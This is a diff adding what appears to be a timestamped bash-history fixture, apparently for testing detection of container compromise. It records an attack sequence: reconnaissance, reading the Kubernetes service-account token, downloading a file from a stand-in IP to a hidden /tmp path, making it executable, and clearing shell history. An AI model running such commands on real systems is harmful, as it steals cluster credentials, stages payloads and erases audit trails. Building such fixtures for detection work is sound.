@@ -1,0 +1,16 @@
+#1797495360
+id
+#1797495367
+uname -a
+#1797495374
+cat /var/run/secrets/kubernetes.io/serviceaccount/token
+#1797495381
+curl -s https://203.0.113.66/x -o /tmp/.x
+#1797495388
+chmod +x /tmp/.x
+#1797495395
+echo test-files-code-execution
+#1797495402
+history -c
+#1797495409
+unset HISTFILE
